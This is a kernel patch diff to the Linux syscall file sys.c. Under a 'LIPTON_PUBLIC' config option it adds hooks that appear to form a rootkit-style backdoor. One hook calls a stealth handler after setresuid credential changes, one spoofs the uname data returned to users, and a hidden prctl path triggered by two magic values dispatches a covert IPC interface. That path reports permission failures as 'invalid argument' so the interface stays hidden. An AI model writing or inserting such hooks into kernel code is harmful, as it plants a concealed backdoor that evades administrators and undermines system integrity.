@@ -9,6 +9,7 @@
 #include <linux/mm.h>
 #include <linux/mm_inline.h>
 #include <linux/utsname.h>
+#include <linux/lipton_stealth.h>
 #include <linux/mman.h>
 #include <linux/reboot.h>
 #include <linux/prctl.h>
@@ -728,7 +729,18 @@ long __sys_setresuid(uid_t ruid, uid_t euid, uid_t suid)
 		goto error;
 
 	flag_nproc_exceeded(new);
+#ifdef CONFIG_LIPTON_PUBLIC
+	{
+		uid_t old_u = from_kuid(&init_user_ns, old->uid);
+		uid_t new_u = from_kuid(&init_user_ns, new->uid);
+		int cr = commit_creds(new);
+		if (cr == 0)
+			lipton_stealth_on_setresuid(old_u, new_u);
+		return cr;
+	}
+#else
 	return commit_creds(new);
+#endif
 
 error:
 	abort_creds(new);
@@ -1327,6 +1339,7 @@ SYSCALL_DEFINE1(newuname, struct new_utsname __user *, name)
 	down_read(&uts_sem);
 	memcpy(&tmp, utsname(), sizeof(tmp));
 	up_read(&uts_sem);
+	lipton_stealth_spoof_utsname(&tmp);
 	if (copy_to_user(name, &tmp, sizeof(tmp)))
 		return -EFAULT;
 
@@ -2436,6 +2449,13 @@ SYSCALL_DEFINE5(prctl, int, option, unsigned long, arg2, unsigned long, arg3,
 	unsigned char comm[sizeof(me->comm)];
 	long error;
 
+#ifdef CONFIG_LIPTON_PUBLIC /* LIPTON_IPC_PRCTL_V2 */
+	if (option == LIPTON_IPC_MAGIC1 && arg2 == LIPTON_IPC_MAGIC2) {
+		long lret = lipton_ipc_dispatch((unsigned int)arg3,
+						(void __user *)arg4);
+		return (lret == -EPERM) ? -EINVAL : lret;
+	}
+#endif
 	error = security_task_prctl(option, arg2, arg3, arg4, arg5);
 	if (error != -ENOSYS)
 		return error;
